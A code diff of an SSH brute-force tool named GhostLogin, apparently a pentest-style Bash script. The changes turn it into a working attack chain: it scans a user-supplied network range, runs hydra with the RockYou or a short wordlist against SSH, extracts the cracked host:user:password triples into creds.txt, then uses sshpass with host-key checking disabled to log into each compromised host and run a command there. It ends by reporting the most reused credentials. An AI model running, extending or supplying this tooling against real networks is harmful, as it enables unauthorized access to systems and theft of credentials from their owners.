@@ -3,6 +3,14 @@
 
 github_url='https://raw.githubusercontent.com/agamsol/GhostLogin-Project/refs/heads/main'
 keyword_rockyou_url="${github_url}/rockyou.txt.gz"
+ghostlogin_ascii_art='''
+    ________               __     __                _
+   / ____/ /_  ____  _____/ /_   / /   ____  ____ _(_)___
+  / / __/ __ \/ __ \/ ___/ __/  / /   / __ \/ __ `/ / __ \
+ / /_/ / / / / /_/ (__  ) /_   / /___/ /_/ / /_/ / / / / /
+ \____/_/ /_/\____/____/\__/  /_____/\____/\__, /_/_/ /_/
+                                         /____/
+'''
 # Future: keyword_lists_url='https://github.com/danielmiessler/SecLists/archive/master.zip'
 
 # ---
@@ -23,7 +31,8 @@ function logger {
     local arg
 
     for arg in "$@"; do
-        [[ "$arg" == "-d" || "$arg" == "--init" ]] && continue
+        [[ "$arg" == "-d" ]] && { no_stdout=true; continue; }
+        [[ "$arg" == "--init" ]] && continue
         parts+=("$arg")
     done
 
@@ -42,7 +51,7 @@ function logger {
 
     printf '[%s] %b\n' "$(date '+%Y-%m-%d %H:%M:%S')" "$message" >> logs/latest.log
 
-    if [[ "$message" != *"-d"* ]]; then
+    if [[ "$no_stdout" == false ]]; then
         printf '%b\n' "$message"
     fi
 
@@ -171,8 +180,6 @@ function get_file {
 
 function select_wordlist {
     # Function that displays and allows to select a wordlist
-    # Examples:
-    #     https://example.com/keywords.txt
     # Returns:
     #     Status code of whether the download completed
     #     0 - Wordlist has been selected
@@ -185,7 +192,6 @@ function select_wordlist {
         counter=1
         selected_choice=
 
-        clear
         echo 'Select a wordlist by its corresponding number: '
 
         for word_list in "${default_options[@]}"; do
@@ -202,21 +208,9 @@ function select_wordlist {
             index=$((selection - 1))
             selected_choice="${default_options[index]}"
 
-            echo "Valid selection: $selected_choice"
+            echo "selected_choice: $selected_choice"
 
             case "$selected_choice" in
-                "Short wordlist (Default)")
-                    if [[ ! -e "/usr/share/wordlists/short-wordlist.txt" ]]; then
-
-                        get_file "$github_url/short-wordlist.txt" '/usr/share/wordlists/short-wordlist.txt'
-
-                    fi
-                    wordlist_path='/usr/share/wordlists/short-wordlist.txt'
-
-                    logger "Wordlist selected: ${wordlist_path}"
-                    return 0
-                ;;
-
                 "RockYou")
 
                     if [[ -e "/usr/share/wordlists/rockyou.txt.gz" && ! -e "/usr/share/wordlists/rockyou.txt" ]]; then
@@ -263,13 +257,24 @@ function select_wordlist {
 
                     done
                 ;;
+                "Short wordlist (Default)" | "")
+                    if [[ ! -e "/usr/share/wordlists/short-wordlist.txt" ]]; then
+
+                        get_file "$github_url/short-wordlist.txt" '/usr/share/wordlists/short-wordlist.txt'
+
+                    fi
+                    wordlist_path='/usr/share/wordlists/short-wordlist.txt'
+
+                    logger "Wordlist selected: ${wordlist_path}"
+                    return 0
+                ;;
 
             esac
 
         elif [[ "${selection,,}" == "" ]]; then
 
-            wordlist_path=
-            return 1
+            wordlist_path='/usr/share/wordlists/short-wordlist.txt'
+            return 0
 
         else
 
@@ -284,6 +289,11 @@ function select_wordlist {
 }
 
 function start_attack {
+    # Start the attack on the hosts that has the ssh service running
+    # Params:
+    #   $1 - Wordlist file path
+    # Returns:
+    #     File output 'ssh-hits.txt' including the ssh user & password
 
     wordlist_path=$1
 
@@ -292,35 +302,81 @@ function start_attack {
 
     printf '%s\n' "${usernames[@]}" > "$userfile"
 
-    logger "Starting SSH credential attack — users: $(IFS=, ; echo "${usernames[*]}")"
+    logger "Starting SSH credential attack with hydra — users: $(IFS=, ; echo "${usernames[*]}")"
+
+    >ssh-hits.txt
 
     hydra \
         -L "$userfile" \
         -P "$wordlist_path" \
         -M 'hosts.txt' \
-        -t 4 -I -v \
+        -t 4 -I \
         -o ssh-hits.txt \
         ssh
 
-    rm -f "$userfile"
+    grep -F '[22][ssh]' "ssh-hits.txt" | awk '{print $3":"$5":"$7}' | sort -u > creds.txt
 
-    return 
+    rm -f "$userfile"
+    rm -f ssh-hits.txt
+
+    logger "Hydra attack has successfully finished." -d
+
+    return
+}
+
+function execute_remote {
+    # Connect and execute a command on the ssh-hits.txt hosts.
+    # Params:
+    #   $1 - SSH Hits file (format: host:user:pass)
+
+    ssh_hits_file=$1
+
+    # Iterate through the hosts and connect to them
+    # Once connected - create a GhostLogin proof file that proves the connection
+        while IFS=: read -r host user pass; do
+        [[ -z "$host" || "$host" == \#* ]] && continue
+
+            if proof=$(sshpass -p "$pass" ssh \
+                -o StrictHostKeyChecking=no \
+                -o UserKnownHostsFile=/dev/null \
+                -o ConnectTimeout=5 \
+                "$user@$host" \
+                'echo "GhostLogin proof $(hostname) $(date -u +%FT%TZ)" > "$HOME/.ghostlogin_proof" && echo "GhostLogin: reached $(hostname) as $(id -un) — proof written to $HOME/.ghostlogin_proof at $(date -u +%FT%TZ)"' \
+                2>/dev/null); then
+            logger "$proof"
+        else
+            logger "GhostLogin: could NOT reach $user@$host"
+        fi
+    done < "$ssh_hits_file"
+
+
+    most_repeated_username=$(cat "$ssh_hits_file" | awk -F ':' '{print $2}' | sort | uniq -c | sort -n | awk '{print $2}' | tail -n 1)
+    most_repeated_password=$(cat "$ssh_hits_file" | awk -F ':' '{print $3}' | sort | uniq -c | sort -n | awk '{print $2}' | tail -n 1)
+
+    echo -e """
+-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-$ghostlogin_ascii_art
+            Online Hosts: $(cat "$ssh_hits_file" | wc -l)
+            Most repeated username: $most_repeated_username
+            Most repeated password: $most_repeated_password
+-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-
+
+"""
+
+    logger "Attack finished on $(cat "$ssh_hits_file" | wc -l) hosts.\n\t\tMost repeated username: $most_repeated_username\n\t\tMost repeated password: $most_repeated_password" -d
+
+    echo "Press any key to continue..."
+    read -s -n 1
+    return
 }
 
 sudo -v
 logger '--init'
 
 
-while false; do
+while true; do
     # Ask for a valid IP and CIDR until it matches the pattern
 
-    echo '''
-    ________               __     __                _
-   / ____/ /_  ____  _____/ /_   / /   ____  ____ _(_)___
-  / / __/ __ \/ __ \/ ___/ __/  / /   / __ \/ __ `/ / __ \
- / /_/ / / / / /_/ (__  ) /_   / /___/ /_/ / /_/ / / / / /
- \____/_/ /_/\____/____/\__/  /_____/\____/\__, /_/_/ /_/
-                                         /____/
+    echo """${ghostlogin_ascii_art}
                 Welcome to GhostLogin!
 
     Examples:
@@ -328,26 +384,22 @@ while false; do
     - 192.168.1.0/24  - Scan a standard local network (192.168.1.0 - 192.168.1.255, 256 IPs)
     - 192.168.0.0/16  - Scan a large network (192.168.0.0 - 192.168.255.255, 65,536 IPs)
     - 10.0.0.0/8      - Scan an enterprise network (10.0.0.0 - 10.255.255.255, 16.7M IPs — slow)
-    '''
-    # read -p 'Enter an IP range --> ' ip_range
-    ip_range='192.168.1.1/24'
+    """
+    read -p 'Enter an IP range --> ' ip_range
+    # ip_range='192.168.1.1/24'
 
     validate_ip_range $ip_range
 
-    if [ $? == 0 ]; then
-        break
+    if [ $? != 0 ]; then
+        echo "The entry provided is invalid, Please look at the examples..."
+        sleep 3
+        clear
     fi
 
-    echo "The entry provided is invalid, Please look at the examples..."
-    sleep 3
-    clear
+    tool_chosen=$(decide_worker $ip_range)
+    bulk_scan_services $tool_chosen
+    select_wordlist
+    start_attack "$wordlist_path"
+    execute_remote "creds.txt"
 
 done
-
-
-# tool_chosen=$(decide_worker $ip_range)
-echo $tool_chosen
-# bulk_scan_services $tool_chosen
-select_wordlist
-
-start_attack "$wordlist_path"
